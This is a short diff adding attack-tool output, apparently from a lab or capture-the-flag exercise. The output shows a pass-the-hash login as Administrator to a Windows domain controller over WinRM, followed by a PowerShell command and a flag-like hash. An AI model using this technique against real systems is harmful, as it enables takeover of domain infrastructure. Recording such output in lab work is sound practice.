@@ -1,0 +1,4 @@
+WINRM                    10.1.166.161    5985   DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:sern.local) 
+WINRM                    10.1.166.161    5985   DC01             [+] sern.local\Administrator:<REDACTED_NT_HASH> (Pwn3d!)
+WINRM                    10.1.166.161    5985   DC01             [+] Executed command (shell type: powershell)
+WINRM                    10.1.166.161    5985   DC01             cc49b632f5deb30dca58eac332f73dc2
